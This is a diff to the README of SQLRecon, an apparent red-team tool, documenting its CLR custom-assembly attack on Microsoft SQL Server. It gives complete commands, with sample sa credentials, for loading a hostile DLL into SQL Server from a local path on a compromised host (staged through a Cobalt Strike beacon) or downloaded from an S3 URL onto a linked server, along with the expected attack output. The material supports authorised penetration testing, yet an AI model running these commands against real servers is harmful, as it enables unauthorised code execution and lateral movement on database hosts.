@@ -351,12 +351,19 @@ SUCCESS: Disabled CLR
 
 ## clr
 
-Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
-- Upload hollow.dll to the system you have a beacon on
-- Then use inline-ExecuteAssembly or execute-assembly to specify the location of the DLL on disk
-- You can then delete the DLL after the command has run
+A custom .NET assembly can be supplied to SQLRecon in three ways:
+- Local file path
+- SMB file path
+- HTTP/S URL
 
 Please refer to [sql.cs](https://gist.github.com/skahwah/c92a8ce41f529f40c14715c91b8f90ce) or [hollow.cs](https://gist.github.com/skahwah/a585e176e4a5cf319b0c759637f5c410) to see how to build a custom DLL that is compatible with SQL CLR attacks.
+
+### File Path
+
+If you are looking to supply the DLL using a local file path, please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
+- Upload `hollow.dll` to the system you have a beacon on.
+- Then use `inline-ExecuteAssembly` or `execute-assembly` to execute `SQLRecon`. The location of the DLL on disk should be passed into the `-o` flag.
+- You can then delete the DLL after the command has run.
 
 `SQLRecon.exe -a Local -s SQL02 -d master -u sa -p Password123 -m clr -o c:\temp\hollow.dll -f BaconTime`
 
@@ -375,6 +382,29 @@ Expected output:
 [+] Executing DLL ...
 
 [+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
+```
+
+### HTTP/S URL
+
+You can also supply the location of a DLL to `SQLRecon` via a HTTP or HTTPS link. In the example below, I've uploaded `sql.dll` to an AWS S3 bucket and created a temporary pre-signed URL. 
+
+`SQLRecon.exe -a Windows -s sql02 -m lclr -l sql03 -o https://temporary-bucket-uno.s3.us-east-1.amazonaws.com/sql.dll?response-content-disposition=inline&X-Amz-Security-Token=IQoJb3J<snipped>41e -f CustomFunctionName`
+
+Expected output:
+```
+[+] Performing CLR custom assembly attack on sql03 via sql02:
+
+[+] Downloading DLL from: https://temporary-bucket-uno.s3.us-east-1.amazonaws.com/sql.dll?response-content-disposition=inline&X-Amz-Security-Token=IQoJb3J<snipped>41e
+
+[+] DLL is 3584 bytes, this will take a minute ...
+
+[!] Hash already exists in sp_add_trusted_assembly. Deleting it before moving forward.
+
+[+] SUCCESS: Added SHA-512 hash for https://temporary-bucket-uno.s3.us-east-1.amazonaws.com/sql.dll?response-content-disposition=inline&X-Amz-Security-Token=IQoJb3J<snipped>41e to sp_add_trusted_assembly.
+
+[+] Loading DLL into stored procedure 'CustomFunctionName'
+
+[!] ERROR: Unable to load DLL into Custom Stored Procedure. Deleting assembly and stored procedure.
 ```
 
 ## agentstatus
